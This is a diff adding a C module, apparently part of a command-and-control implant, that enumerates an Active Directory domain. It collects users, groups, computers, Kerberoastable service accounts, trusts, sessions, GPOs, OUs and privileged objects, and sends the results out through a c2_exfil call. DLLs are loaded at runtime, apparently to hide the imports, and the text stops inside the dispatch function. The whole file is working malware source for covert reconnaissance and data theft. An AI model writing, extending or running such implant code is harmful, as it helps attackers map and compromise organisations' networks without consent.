@@ -1,0 +1,719 @@
+#include "mod_adenum.h"
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+
+#ifdef _WIN32
+#include <windows.h>
+#include <ntsecapi.h>
+#include <winldap.h>
+#include <winber.h>
+#include <dsgetdc.h>
+#include <lm.h>
+/* wldap32 and netapi32 loaded at runtime — do NOT add pragma comment or link flags */
+typedef LDAP*  (CDECL *fn_ldap_initA)(PCHAR,ULONG);
+typedef ULONG  (CDECL *fn_ldap_set_option)(LDAP*,int,void*);
+typedef ULONG  (CDECL *fn_ldap_bind_sA)(LDAP*,PCHAR,PCHAR,ULONG);
+typedef ULONG  (CDECL *fn_ldap_unbind)(LDAP*);
+typedef ULONG  (CDECL *fn_ldap_search_sA)(LDAP*,PCHAR,ULONG,PCHAR,PCHAR*,ULONG,LDAPMessage**);
+typedef LDAPMessage* (CDECL *fn_ldap_first_entry)(LDAP*,LDAPMessage*);
+typedef LDAPMessage* (CDECL *fn_ldap_next_entry)(LDAP*,LDAPMessage*);
+typedef PCHAR* (CDECL *fn_ldap_get_valuesA)(LDAP*,LDAPMessage*,PCHAR);
+typedef ULONG  (CDECL *fn_ldap_value_freeA)(PCHAR*);
+typedef ULONG  (CDECL *fn_ldap_msgfree)(LDAPMessage*);
+static HMODULE _g_hLdap = NULL;
+static fn_ldap_initA       _p_ldap_initA       = NULL;
+static fn_ldap_set_option  _p_ldap_set_option  = NULL;
+static fn_ldap_bind_sA     _p_ldap_bind_sA     = NULL;
+static fn_ldap_unbind      _p_ldap_unbind      = NULL;
+static fn_ldap_search_sA   _p_ldap_search_sA   = NULL;
+static fn_ldap_first_entry _p_ldap_first_entry = NULL;
+static fn_ldap_next_entry  _p_ldap_next_entry  = NULL;
+static fn_ldap_get_valuesA _p_ldap_get_valuesA = NULL;
+static fn_ldap_value_freeA _p_ldap_value_freeA = NULL;
+static fn_ldap_msgfree     _p_ldap_msgfree     = NULL;
+static void _ldap_load(void) {
+    if (_g_hLdap) return;
+    _g_hLdap = LoadLibraryA("wldap32.dll");
+    if (!_g_hLdap) return;
+    _p_ldap_initA       = (fn_ldap_initA)GetProcAddress(_g_hLdap, "ldap_initA");
+    _p_ldap_set_option  = (fn_ldap_set_option)GetProcAddress(_g_hLdap, "ldap_set_option");
+    _p_ldap_bind_sA     = (fn_ldap_bind_sA)GetProcAddress(_g_hLdap, "ldap_bind_sA");
+    _p_ldap_unbind      = (fn_ldap_unbind)GetProcAddress(_g_hLdap, "ldap_unbind");
+    _p_ldap_search_sA   = (fn_ldap_search_sA)GetProcAddress(_g_hLdap, "ldap_search_sA");
+    _p_ldap_first_entry = (fn_ldap_first_entry)GetProcAddress(_g_hLdap, "ldap_first_entry");
+    _p_ldap_next_entry  = (fn_ldap_next_entry)GetProcAddress(_g_hLdap, "ldap_next_entry");
+    _p_ldap_get_valuesA = (fn_ldap_get_valuesA)GetProcAddress(_g_hLdap, "ldap_get_valuesA");
+    _p_ldap_value_freeA = (fn_ldap_value_freeA)GetProcAddress(_g_hLdap, "ldap_value_freeA");
+    _p_ldap_msgfree     = (fn_ldap_msgfree)GetProcAddress(_g_hLdap, "ldap_msgfree");
+}
+#define ldap_initA(h,p)             (_ldap_load(), _p_ldap_initA ? _p_ldap_initA(h,p) : NULL)
+#define ldap_set_option(l,o,v)      (_ldap_load(), _p_ldap_set_option ? _p_ldap_set_option(l,o,v) : LDAP_NOT_SUPPORTED)
+#define ldap_bind_sA(l,d,c,m)       (_ldap_load(), _p_ldap_bind_sA ? _p_ldap_bind_sA(l,d,c,m) : LDAP_NOT_SUPPORTED)
+#define ldap_unbind(l)              (_ldap_load(), _p_ldap_unbind ? _p_ldap_unbind(l) : (ULONG)0)
+#define ldap_search_sA(l,b,s,f,a,o,r) (_ldap_load(), _p_ldap_search_sA ? _p_ldap_search_sA(l,b,s,f,a,o,r) : LDAP_NOT_SUPPORTED)
+#define ldap_first_entry(l,m)       (_ldap_load(), _p_ldap_first_entry ? _p_ldap_first_entry(l,m) : NULL)
+#define ldap_next_entry(l,e)        (_ldap_load(), _p_ldap_next_entry ? _p_ldap_next_entry(l,e) : NULL)
+#define ldap_get_valuesA(l,e,a)     (_ldap_load(), _p_ldap_get_valuesA ? _p_ldap_get_valuesA(l,e,a) : NULL)
+#define ldap_value_freeA(v)         (_ldap_load(), _p_ldap_value_freeA ? _p_ldap_value_freeA(v) : (ULONG)0)
+#define ldap_msgfree(m)             (_ldap_load(), _p_ldap_msgfree ? _p_ldap_msgfree(m) : (ULONG)0)
+typedef DWORD  (WINAPI *fn_DsGetDcNameA)(LPCSTR,LPCSTR,GUID*,LPCSTR,ULONG,PDOMAIN_CONTROLLER_INFOA*);
+typedef NET_API_STATUS (WINAPI *fn_NetApiBufferFree)(LPVOID);
+typedef NET_API_STATUS (WINAPI *fn_NetSessionEnum)(LPCWSTR,LPCWSTR,LPCWSTR,DWORD,LPBYTE*,DWORD,LPDWORD,LPDWORD,LPDWORD);
+static HMODULE _g_hNet = NULL;
+static fn_DsGetDcNameA     _pDsGetDcNameA     = NULL;
+static fn_NetApiBufferFree _pNetApiBufferFree  = NULL;
+static fn_NetSessionEnum   _pNetSessionEnum    = NULL;
+static void _net_load(void) {
+    if (_g_hNet) return;
+    _g_hNet = LoadLibraryA("netapi32.dll");
+    if (!_g_hNet) return;
+    _pDsGetDcNameA    = (fn_DsGetDcNameA)GetProcAddress(_g_hNet, "DsGetDcNameA");
+    _pNetApiBufferFree = (fn_NetApiBufferFree)GetProcAddress(_g_hNet, "NetApiBufferFree");
+    _pNetSessionEnum   = (fn_NetSessionEnum)GetProcAddress(_g_hNet, "NetSessionEnum");
+}
+#define DsGetDcNameA(a,b,c,d,e,f)       (_net_load(), _pDsGetDcNameA ? _pDsGetDcNameA(a,b,c,d,e,f) : ERROR_NOT_SUPPORTED)
+#define NetApiBufferFree(p)              (_net_load(), _pNetApiBufferFree ? _pNetApiBufferFree(p) : (NET_API_STATUS)0)
+#define NetSessionEnum(a,b,c,d,e,f,g,h,i) (_net_load(), _pNetSessionEnum ? _pNetSessionEnum(a,b,c,d,e,f,g,h,i) : NERR_ServerNotStarted)
+#endif
+
+#include <stdio.h>
+#include <string.h>
+#include <stdlib.h>
+#include <stdarg.h>
+
+#define AD_BUF_SZ 524288
+#define AD_PAGE_SZ 500
+
+static char ad_buf[AD_BUF_SZ];
+static int  ad_pos = 0;
+
+static void ad_reset(void) { ad_pos = 0; ad_buf[0] = '\0'; }
+
+static void ad_append(const char *fmt, ...) {
+    va_list args;
+    va_start(args, fmt);
+    int remaining = AD_BUF_SZ - ad_pos;
+    if (remaining > 1) {
+        int w = vsnprintf(ad_buf + ad_pos, remaining, fmt, args);
+        if (w > 0 && w < remaining) ad_pos += w;
+    }
+    va_end(args);
+}
+
+static void ad_flush(const char *host, int port) {
+    (void)host; (void)port;
+    if (ad_pos > 0)
+        c2_exfil("ADENUM", ad_buf, ad_pos);
+    ad_reset();
+}
+
+int mod_adenum_init(void) { return 0; }
+void mod_adenum_cleanup(void) {}
+
+#ifdef _WIN32
+
+static LDAP *ad_ldap = NULL;
+static char  ad_base_dn[512] = {0};
+
+static int ad_connect(void) {
+    if (ad_ldap) return 0;
+
+    PDOMAIN_CONTROLLER_INFOA dci = NULL;
+    DWORD r = DsGetDcNameA(NULL, NULL, NULL, NULL,
+                           DS_DIRECTORY_SERVICE_REQUIRED | DS_RETURN_DNS_NAME, &dci);
+    if (r != ERROR_SUCCESS || !dci) return -1;
+
+    char *dc = dci->DomainControllerName;
+    while (*dc == '\\') dc++;
+
+    ad_ldap = ldap_initA(dc, LDAP_PORT);
+    if (!ad_ldap) { NetApiBufferFree(dci); return -1; }
+
+    ULONG version = LDAP_VERSION3;
+    ldap_set_option(ad_ldap, LDAP_OPT_PROTOCOL_VERSION, &version);
+    ULONG refopt = 0;
+    ldap_set_option(ad_ldap, LDAP_OPT_REFERRALS, &refopt);
+
+    r = ldap_bind_sA(ad_ldap, NULL, NULL, LDAP_AUTH_NEGOTIATE);
+    if (r != LDAP_SUCCESS) {
+        ldap_unbind(ad_ldap);
+        ad_ldap = NULL;
+        NetApiBufferFree(dci);
+        return -1;
+    }
+
+    char *dom = dci->DomainName;
+    ad_base_dn[0] = '\0';
+    char *p = dom;
+    int first = 1;
+    while (p && *p) {
+        char *dot = strchr(p, '.');
+        int len = dot ? (int)(dot - p) : (int)strlen(p);
+        char part[128];
+        snprintf(part, sizeof(part), "%sDC=%.*s", first ? "" : ",", len, p);
+        strcat(ad_base_dn, part);
+        first = 0;
+        p = dot ? dot + 1 : NULL;
+    }
+
+    NetApiBufferFree(dci);
+    return 0;
+}
+
+static void ad_disconnect(void) {
+    if (ad_ldap) {
+        ldap_unbind(ad_ldap);
+        ad_ldap = NULL;
+    }
+}
+
+static char *ad_get_attr(LDAP *ld, LDAPMessage *entry, const char *name) {
+    char **vals = ldap_get_valuesA(ld, entry, (char *)name);
+    if (!vals || !vals[0]) return NULL;
+    static char buf[2048];
+    strncpy(buf, vals[0], sizeof(buf) - 1);
+    buf[sizeof(buf) - 1] = '\0';
+    ldap_value_freeA(vals);
+    return buf;
+}
+
+static void ad_get_multi(LDAP *ld, LDAPMessage *entry, const char *name,
+                         char *out, int out_sz) {
+    char **vals = ldap_get_valuesA(ld, entry, (char *)name);
+    out[0] = '\0';
+    if (!vals) return;
+    int pos = 0;
+    for (int i = 0; vals[i]; i++) {
+        int w = snprintf(out + pos, out_sz - pos, "%s%s", i ? "," : "", vals[i]);
+        if (w > 0 && pos + w < out_sz) pos += w;
+        else break;
+    }
+    ldap_value_freeA(vals);
+}
+
+static void ad_enum_users(void) {
+    ad_append("{\"type\":\"users\",\"data\":[");
+    char *attrs[] = {"sAMAccountName", "distinguishedName", "memberOf",
+                     "adminCount", "lastLogon", "pwdLastSet",
+                     "userAccountControl", "description",
+                     "servicePrincipalName", "mail", NULL};
+    LDAPMessage *res = NULL;
+    ULONG r = ldap_search_sA(ad_ldap, ad_base_dn, LDAP_SCOPE_SUBTREE,
+                              "(&(objectClass=user)(objectCategory=person))",
+                              attrs, 0, &res);
+    if (r != LDAP_SUCCESS) { ad_append("]}"); return; }
+
+    int first = 1;
+    for (LDAPMessage *e = ldap_first_entry(ad_ldap, res); e;
+         e = ldap_next_entry(ad_ldap, e)) {
+        char *sam = ad_get_attr(ad_ldap, e, "sAMAccountName");
+        if (!sam) continue;
+        char samCopy[256]; strncpy(samCopy, sam, 255); samCopy[255] = '\0';
+        char *dn = ad_get_attr(ad_ldap, e, "distinguishedName");
+        char dnCopy[512] = {0}; if (dn) { strncpy(dnCopy, dn, 511); }
+        char *ac = ad_get_attr(ad_ldap, e, "adminCount");
+        char *uac = ad_get_attr(ad_ldap, e, "userAccountControl");
+        char *desc = ad_get_attr(ad_ldap, e, "description");
+        char *mail = ad_get_attr(ad_ldap, e, "mail");
+        char spns[1024]; ad_get_multi(ad_ldap, e, "servicePrincipalName", spns, sizeof(spns));
+        char groups[2048]; ad_get_multi(ad_ldap, e, "memberOf", groups, sizeof(groups));
+
+        if (!first) ad_append(",");
+        first = 0;
+        ad_append("{\"sam\":\"%s\"", samCopy);
+        if (dnCopy[0]) ad_append(",\"dn\":\"%s\"", dnCopy);
+        if (ac) ad_append(",\"admin\":%s", ac);
+        if (uac) ad_append(",\"uac\":%s", uac);
+        if (desc) ad_append(",\"desc\":\"%s\"", desc);
+        if (mail) ad_append(",\"mail\":\"%s\"", mail);
+        if (spns[0]) ad_append(",\"spns\":\"%s\"", spns);
+        if (groups[0]) ad_append(",\"groups\":\"%s\"", groups);
+        ad_append("}");
+
+        if (ad_pos > AD_BUF_SZ - 4096) break;
+    }
+    ldap_msgfree(res);
+    ad_append("]}");
+}
+
+static void ad_enum_groups(void) {
+    ad_append("{\"type\":\"groups\",\"data\":[");
+    char *attrs[] = {"sAMAccountName", "distinguishedName", "member",
+                     "description", "adminCount", NULL};
+    LDAPMessage *res = NULL;
+    ULONG r = ldap_search_sA(ad_ldap, ad_base_dn, LDAP_SCOPE_SUBTREE,
+                              "(objectClass=group)", attrs, 0, &res);
+    if (r != LDAP_SUCCESS) { ad_append("]}"); return; }
+
+    int first = 1;
+    for (LDAPMessage *e = ldap_first_entry(ad_ldap, res); e;
+         e = ldap_next_entry(ad_ldap, e)) {
+        char *sam = ad_get_attr(ad_ldap, e, "sAMAccountName");
+        if (!sam) continue;
+        char samCopy[256]; strncpy(samCopy, sam, 255); samCopy[255] = '\0';
+        char *ac = ad_get_attr(ad_ldap, e, "adminCount");
+        char *desc = ad_get_attr(ad_ldap, e, "description");
+        char members[4096]; ad_get_multi(ad_ldap, e, "member", members, sizeof(members));
+
+        if (!first) ad_append(",");
+        first = 0;
+        ad_append("{\"sam\":\"%s\"", samCopy);
+        if (ac) ad_append(",\"admin\":%s", ac);
+        if (desc) ad_append(",\"desc\":\"%s\"", desc);
+        if (members[0]) ad_append(",\"members\":\"%s\"", members);
+        ad_append("}");
+
+        if (ad_pos > AD_BUF_SZ - 4096) break;
+    }
+    ldap_msgfree(res);
+    ad_append("]}");
+}
+
+static void ad_enum_computers(void) {
+    ad_append("{\"type\":\"computers\",\"data\":[");
+    char *attrs[] = {"sAMAccountName", "dNSHostName", "operatingSystem",
+                     "operatingSystemVersion", "lastLogon",
+                     "servicePrincipalName", "userAccountControl", NULL};
+    LDAPMessage *res = NULL;
+    ULONG r = ldap_search_sA(ad_ldap, ad_base_dn, LDAP_SCOPE_SUBTREE,
+                              "(objectClass=computer)", attrs, 0, &res);
+    if (r != LDAP_SUCCESS) { ad_append("]}"); return; }
+
+    int first = 1;
+    for (LDAPMessage *e = ldap_first_entry(ad_ldap, res); e;
+         e = ldap_next_entry(ad_ldap, e)) {
+        char *sam = ad_get_attr(ad_ldap, e, "sAMAccountName");
+        if (!sam) continue;
+        char samCopy[256]; strncpy(samCopy, sam, 255); samCopy[255] = '\0';
+        char *dns = ad_get_attr(ad_ldap, e, "dNSHostName");
+        char dnsCopy[256] = {0}; if (dns) { strncpy(dnsCopy, dns, 255); }
+        char *os = ad_get_attr(ad_ldap, e, "operatingSystem");
+        char osCopy[128] = {0}; if (os) { strncpy(osCopy, os, 127); }
+        char *osv = ad_get_attr(ad_ldap, e, "operatingSystemVersion");
+        char *uac = ad_get_attr(ad_ldap, e, "userAccountControl");
+        char spns[1024]; ad_get_multi(ad_ldap, e, "servicePrincipalName", spns, sizeof(spns));
+
+        if (!first) ad_append(",");
+        first = 0;
+        ad_append("{\"sam\":\"%s\"", samCopy);
+        if (dnsCopy[0]) ad_append(",\"dns\":\"%s\"", dnsCopy);
+        if (osCopy[0]) ad_append(",\"os\":\"%s\"", osCopy);
+        if (osv) ad_append(",\"osv\":\"%s\"", osv);
+        if (uac) ad_append(",\"uac\":%s", uac);
+        if (spns[0]) ad_append(",\"spns\":\"%s\"", spns);
+        ad_append("}");
+
+        if (ad_pos > AD_BUF_SZ - 4096) break;
+    }
+    ldap_msgfree(res);
+    ad_append("]}");
+}
+
+static void ad_enum_spns(void) {
+    ad_append("{\"type\":\"spns\",\"data\":[");
+    char *attrs[] = {"sAMAccountName", "servicePrincipalName",
+                     "pwdLastSet", "memberOf", "adminCount", NULL};
+    LDAPMessage *res = NULL;
+    ULONG r = ldap_search_sA(ad_ldap, ad_base_dn, LDAP_SCOPE_SUBTREE,
+                              "(&(objectClass=user)(servicePrincipalName=*)"
+                              "(!(objectClass=computer))"
+                              "(!(userAccountControl:1.2.840.113556.1.4.803:=2)))",
+                              attrs, 0, &res);
+    if (r != LDAP_SUCCESS) { ad_append("]}"); return; }
+
+    int first = 1;
+    for (LDAPMessage *e = ldap_first_entry(ad_ldap, res); e;
+         e = ldap_next_entry(ad_ldap, e)) {
+        char *sam = ad_get_attr(ad_ldap, e, "sAMAccountName");
+        if (!sam) continue;
+        char samCopy[256]; strncpy(samCopy, sam, 255); samCopy[255] = '\0';
+        char *ac = ad_get_attr(ad_ldap, e, "adminCount");
+        char spns[2048]; ad_get_multi(ad_ldap, e, "servicePrincipalName", spns, sizeof(spns));
+        char groups[2048]; ad_get_multi(ad_ldap, e, "memberOf", groups, sizeof(groups));
+
+        if (!first) ad_append(",");
+        first = 0;
+        ad_append("{\"sam\":\"%s\",\"spns\":\"%s\"", samCopy, spns);
+        if (ac) ad_append(",\"admin\":%s", ac);
+        if (groups[0]) ad_append(",\"groups\":\"%s\"", groups);
+        ad_append("}");
+    }
+    ldap_msgfree(res);
+    ad_append("]}");
+}
+
+static void ad_enum_trusts(void) {
+    ad_append("{\"type\":\"trusts\",\"data\":[");
+    char *attrs[] = {"flatName", "trustPartner", "trustDirection",
+                     "trustType", "trustAttributes", NULL};
+    char filter[] = "(objectClass=trustedDomain)";
+    LDAPMessage *res = NULL;
+    ULONG r = ldap_search_sA(ad_ldap, ad_base_dn, LDAP_SCOPE_SUBTREE,
+                              filter, attrs, 0, &res);
+    if (r != LDAP_SUCCESS) { ad_append("]}"); return; }
+
+    int first = 1;
+    for (LDAPMessage *e = ldap_first_entry(ad_ldap, res); e;
+         e = ldap_next_entry(ad_ldap, e)) {
+        char *partner = ad_get_attr(ad_ldap, e, "trustPartner");
+        if (!partner) continue;
+        char partnerCopy[256]; strncpy(partnerCopy, partner, 255); partnerCopy[255] = '\0';
+        char *flat = ad_get_attr(ad_ldap, e, "flatName");
+        char flatCopy[64] = {0}; if (flat) { strncpy(flatCopy, flat, 63); }
+        char *dir = ad_get_attr(ad_ldap, e, "trustDirection");
+        char *type = ad_get_attr(ad_ldap, e, "trustType");
+        char *ta = ad_get_attr(ad_ldap, e, "trustAttributes");
+
+        const char *dir_str = "unknown";
+        if (dir) {
+            int d = atoi(dir);
+            if (d == 1) dir_str = "inbound";
+            else if (d == 2) dir_str = "outbound";
+            else if (d == 3) dir_str = "bidirectional";
+        }
+
+        if (!first) ad_append(",");
+        first = 0;
+        ad_append("{\"partner\":\"%s\",\"flat\":\"%s\",\"dir\":\"%s\"",
+                  partnerCopy, flatCopy, dir_str);
+        if (type) ad_append(",\"type\":%s", type);
+        if (ta) ad_append(",\"attrs\":%s", ta);
+        ad_append("}");
+    }
+    ldap_msgfree(res);
+    ad_append("]}");
+}
+
+static void ad_enum_forest_trusts(void) {
+    ad_append("{\"type\":\"forest_trusts\",\"data\":[");
+
+    typedef DWORD (WINAPI *fn_DsEnumDomainTrusts)(
+        LPWSTR, ULONG, PDS_DOMAIN_TRUSTSW *, PULONG);
+    typedef DWORD (WINAPI *fn_DsGetForestTrustInfo)(
+        LPCWSTR, LPCWSTR, PLSA_FOREST_TRUST_INFORMATION *);
+
+    HMODULE hNet = GetModuleHandleA("netapi32.dll");
+    if (!hNet) hNet = LoadLibraryA("netapi32.dll");
+    fn_DsEnumDomainTrusts pEnum = hNet ?
+        (fn_DsEnumDomainTrusts)GetProcAddress(hNet, "DsEnumerateDomainTrustsW") : NULL;
+
+    if (!pEnum) {
+        ad_append("{\"error\":\"DsEnumerateDomainTrustsW not available\"}]}");
+        return;
+    }
+
+    PDS_DOMAIN_TRUSTSW trusts = NULL;
+    ULONG count = 0;
+    /* DS_DOMAIN_DIRECT_OUTBOUND | DS_DOMAIN_DIRECT_INBOUND | DS_DOMAIN_IN_FOREST */
+    DWORD rc = pEnum(NULL, 0x0001 | 0x0002 | 0x0080, &trusts, &count);
+    if (rc != ERROR_SUCCESS || !trusts) {
+        ad_append("{\"error\":\"DsEnumerateDomainTrusts failed: %lu\"}", rc);
+        ad_append("]}");
+        return;
+    }
+
+    int first = 1;
+    for (ULONG i = 0; i < count; i++) {
+        DS_DOMAIN_TRUSTSW *t = &trusts[i];
+        char dns_name[256] = {0}, flat_name[128] = {0};
+        if (t->DnsDomainName)
+            WideCharToMultiByte(CP_ACP, 0, t->DnsDomainName, -1,
+                                dns_name, 255, NULL, NULL);
+        if (t->NetbiosDomainName)
+            WideCharToMultiByte(CP_ACP, 0, t->NetbiosDomainName, -1,
+                                flat_name, 127, NULL, NULL);
+
+        const char *dir_str = "unknown";
+        if ((t->Flags & 0x0001) && (t->Flags & 0x0002)) dir_str = "bidirectional";
+        else if (t->Flags & 0x0001) dir_str = "outbound";
+        else if (t->Flags & 0x0002) dir_str = "inbound";
+
+        int in_forest = (t->Flags & 0x0080) ? 1 : 0;
+        int is_primary = (t->Flags & 0x0004) ? 1 : 0;
+        int is_tree_root = (t->Flags & 0x0008) ? 1 : 0;
+
+        const char *type_str = "external";
+        if (t->TrustType == 1) type_str = "downlevel";
+        else if (t->TrustType == 2) type_str = "uplevel";
+        else if (t->TrustType == 3) type_str = "mit";
+
+        if (!first) ad_append(",");
+        first = 0;
+        ad_append("{\"dns\":\"%s\",\"flat\":\"%s\",\"dir\":\"%s\","
+                  "\"type\":\"%s\",\"in_forest\":%s,\"primary\":%s,"
+                  "\"tree_root\":%s,\"flags\":\"0x%08lx\"",
+                  dns_name, flat_name, dir_str, type_str,
+                  in_forest ? "true" : "false",
+                  is_primary ? "true" : "false",
+                  is_tree_root ? "true" : "false",
+                  t->Flags);
+
+        /* Try to get forest trust info for cross-forest trusts */
+        if (!in_forest && t->DnsDomainName) {
+            HMODULE hAdvapi = GetModuleHandleA("advapi32.dll");
+            if (!hAdvapi) hAdvapi = LoadLibraryA("advapi32.dll");
+            typedef NTSTATUS (NTAPI *fn_LsaOpenPolicy)(PLSA_UNICODE_STRING,
+                PLSA_OBJECT_ATTRIBUTES, ACCESS_MASK, PLSA_HANDLE);
+            typedef NTSTATUS (NTAPI *fn_LsaQueryForestTrust)(LSA_HANDLE,
+                PLSA_UNICODE_STRING, PLSA_FOREST_TRUST_INFORMATION *);
+            typedef NTSTATUS (NTAPI *fn_LsaClose)(LSA_HANDLE);
+            typedef NTSTATUS (NTAPI *fn_LsaFreeMemory)(PVOID);
+
+            fn_LsaOpenPolicy pOpen = hAdvapi ?
+                (fn_LsaOpenPolicy)GetProcAddress(hAdvapi, "LsaOpenPolicy") : NULL;
+            fn_LsaQueryForestTrust pQuery = hAdvapi ?
+                (fn_LsaQueryForestTrust)GetProcAddress(hAdvapi, "LsaQueryForestTrustInformation") : NULL;
+            fn_LsaClose pClose = hAdvapi ?
+                (fn_LsaClose)GetProcAddress(hAdvapi, "LsaClose") : NULL;
+            fn_LsaFreeMemory pFree = hAdvapi ?
+                (fn_LsaFreeMemory)GetProcAddress(hAdvapi, "LsaFreeMemory") : NULL;
+
+            if (pOpen && pQuery && pClose && pFree) {
+                LSA_OBJECT_ATTRIBUTES oa;
+                memset(&oa, 0, sizeof(oa));
+                LSA_HANDLE policy = NULL;
+                NTSTATUS st = pOpen(NULL, &oa, POLICY_VIEW_LOCAL_INFORMATION, &policy);
+                if (st == 0 && policy) {
+                    LSA_UNICODE_STRING trusted_domain;
+                    trusted_domain.Buffer = t->DnsDomainName;
+                    trusted_domain.Length = (USHORT)(wcslen(t->DnsDomainName) * 2);
+                    trusted_domain.MaximumLength = trusted_domain.Length + 2;
+
+                    PLSA_FOREST_TRUST_INFORMATION fti = NULL;
+                    st = pQuery(policy, &trusted_domain, &fti);
+                    if (st == 0 && fti) {
+                        ad_append(",\"forest_domains\":[");
+                        int ffirst = 1;
+                        for (ULONG j = 0; j < fti->RecordCount; j++) {
+                            LSA_FOREST_TRUST_RECORD *rec = fti->Entries[j];
+                            if (rec->ForestTrustType == 2) {
+                                char dname[256] = {0};
+                                WideCharToMultiByte(CP_ACP, 0,
+                                    rec->ForestTrustData.DomainInfo.DnsName.Buffer,
+                                    rec->ForestTrustData.DomainInfo.DnsName.Length / 2,
+                                    dname, 255, NULL, NULL);
+                                char nbname[128] = {0};
+                                WideCharToMultiByte(CP_ACP, 0,
+                                    rec->ForestTrustData.DomainInfo.NetbiosName.Buffer,
+                                    rec->ForestTrustData.DomainInfo.NetbiosName.Length / 2,
+                                    nbname, 127, NULL, NULL);
+                                if (!ffirst) ad_append(",");
+                                ffirst = 0;
+                                ad_append("{\"dns\":\"%s\",\"netbios\":\"%s\"}", dname, nbname);
+                            }
+                        }
+                        ad_append("]");
+                        pFree(fti);
+                    }
+                    pClose(policy);
+                }
+            }
+        }
+
+        /* SID filtering check via trust attributes */
+        int sid_filtering = 0;
+        if (!(t->Flags & 0x0040)) sid_filtering = 1;
+        ad_append(",\"sid_filtering\":%s}", sid_filtering ? "true" : "false");
+    }
+
+    NetApiBufferFree(trusts);
+    ad_append("]}");
+}
+
+static void ad_enum_sessions(void) {
+    ad_append("{\"type\":\"sessions\",\"data\":[");
+
+    PDOMAIN_CONTROLLER_INFOA dci = NULL;
+    DWORD r = DsGetDcNameA(NULL, NULL, NULL, NULL,
+                           DS_DIRECTORY_SERVICE_REQUIRED | DS_RETURN_DNS_NAME, &dci);
+    if (r != ERROR_SUCCESS || !dci) { ad_append("]}"); return; }
+
+    char *dc = dci->DomainControllerName;
+    while (*dc == '\\') dc++;
+
+    wchar_t wdc[256];
+    MultiByteToWideChar(CP_ACP, 0, dc, -1, wdc, 256);
+
+    SESSION_INFO_10 *si = NULL;
+    DWORD read = 0, total = 0, resume = 0;
+    NET_API_STATUS ns = NetSessionEnum(wdc, NULL, NULL, 10,
+                                        (LPBYTE *)&si, MAX_PREFERRED_LENGTH,
+                                        &read, &total, &resume);
+    int first = 1;
+    if (ns == NERR_Success || ns == ERROR_MORE_DATA) {
+        for (DWORD i = 0; i < read; i++) {
+            char user[128] = {0}, client[128] = {0};
+            WideCharToMultiByte(CP_ACP, 0, si[i].sesi10_username, -1,
+                                user, sizeof(user), NULL, NULL);
+            WideCharToMultiByte(CP_ACP, 0, si[i].sesi10_cname, -1,
+                                client, sizeof(client), NULL, NULL);
+            if (!first) ad_append(",");
+            first = 0;
+            ad_append("{\"user\":\"%s\",\"client\":\"%s\",\"time\":%lu,\"idle\":%lu}",
+                      user, client, si[i].sesi10_time, si[i].sesi10_idle_time);
+        }
+        if (si) NetApiBufferFree(si);
+    }
+
+    NetApiBufferFree(dci);
+    ad_append("]}");
+}
+
+static void ad_enum_gpos(void) {
+    ad_append("{\"type\":\"gpos\",\"data\":[");
+    char *attrs[] = {"displayName", "gPCFileSysPath", "flags",
+                     "versionNumber", NULL};
+    LDAPMessage *res = NULL;
+    ULONG r = ldap_search_sA(ad_ldap, ad_base_dn, LDAP_SCOPE_SUBTREE,
+                              "(objectClass=groupPolicyContainer)", attrs, 0, &res);
+    if (r != LDAP_SUCCESS) { ad_append("]}"); return; }
+
+    int first = 1;
+    for (LDAPMessage *e = ldap_first_entry(ad_ldap, res); e;
+         e = ldap_next_entry(ad_ldap, e)) {
+        char *name = ad_get_attr(ad_ldap, e, "displayName");
+        if (!name) continue;
+        char nameCopy[256]; strncpy(nameCopy, name, 255); nameCopy[255] = '\0';
+        char *path = ad_get_attr(ad_ldap, e, "gPCFileSysPath");
+        char pathCopy[512] = {0}; if (path) { strncpy(pathCopy, path, 511); }
+        char *flags = ad_get_attr(ad_ldap, e, "flags");
+
+        if (!first) ad_append(",");
+        first = 0;
+        ad_append("{\"name\":\"%s\"", nameCopy);
+        if (pathCopy[0]) ad_append(",\"path\":\"%s\"", pathCopy);
+        if (flags) ad_append(",\"flags\":%s", flags);
+        ad_append("}");
+    }
+    ldap_msgfree(res);
+    ad_append("]}");
+}
+
+static void ad_enum_ous(void) {
+    ad_append("{\"type\":\"ous\",\"data\":[");
+    char *attrs[] = {"name", "distinguishedName", "gPLink", "description", NULL};
+    LDAPMessage *res = NULL;
+    ULONG r = ldap_search_sA(ad_ldap, ad_base_dn, LDAP_SCOPE_SUBTREE,
+                              "(objectClass=organizationalUnit)", attrs, 0, &res);
+    if (r != LDAP_SUCCESS) { ad_append("]}"); return; }
+
+    int first = 1;
+    for (LDAPMessage *e = ldap_first_entry(ad_ldap, res); e;
+         e = ldap_next_entry(ad_ldap, e)) {
+        char *name = ad_get_attr(ad_ldap, e, "name");
+        if (!name) continue;
+        char nameCopy[128]; strncpy(nameCopy, name, 127); nameCopy[127] = '\0';
+        char *dn = ad_get_attr(ad_ldap, e, "distinguishedName");
+        char dnCopy[512] = {0}; if (dn) { strncpy(dnCopy, dn, 511); }
+        char *gpl = ad_get_attr(ad_ldap, e, "gPLink");
+        char *desc = ad_get_attr(ad_ldap, e, "description");
+
+        if (!first) ad_append(",");
+        first = 0;
+        ad_append("{\"name\":\"%s\"", nameCopy);
+        if (dnCopy[0]) ad_append(",\"dn\":\"%s\"", dnCopy);
+        if (desc) ad_append(",\"desc\":\"%s\"", desc);
+        if (gpl) ad_append(",\"gplink\":\"%s\"", gpl);
+        ad_append("}");
+
+        if (ad_pos > AD_BUF_SZ - 4096) break;
+    }
+    ldap_msgfree(res);
+    ad_append("]}");
+}
+
+static void ad_enum_dacls(void) {
+    ad_append("{\"type\":\"dacls\",\"data\":[");
+    char *attrs[] = {"distinguishedName", "nTSecurityDescriptor", NULL};
+    char *targets[] = {
+        "(&(objectClass=domainDNS))",
+        "(&(objectClass=container)(cn=AdminSDHolder))",
+        NULL
+    };
+
+    int first = 1;
+    for (int t = 0; targets[t]; t++) {
+        LDAPMessage *res = NULL;
+        ULONG r = ldap_search_sA(ad_ldap, ad_base_dn, LDAP_SCOPE_SUBTREE,
+                                  targets[t], attrs, 0, &res);
+        if (r != LDAP_SUCCESS) continue;
+
+        for (LDAPMessage *e = ldap_first_entry(ad_ldap, res); e;
+             e = ldap_next_entry(ad_ldap, e)) {
+            char *dn = ad_get_attr(ad_ldap, e, "distinguishedName");
+            if (!dn) continue;
+            if (!first) ad_append(",");
+            first = 0;
+            ad_append("{\"dn\":\"%s\"}", dn);
+        }
+        ldap_msgfree(res);
+    }
+    ad_append("]}");
+}
+
+static void ad_run(const char *subcmd, const char *host, int port) {
+    if (ad_connect() != 0) {
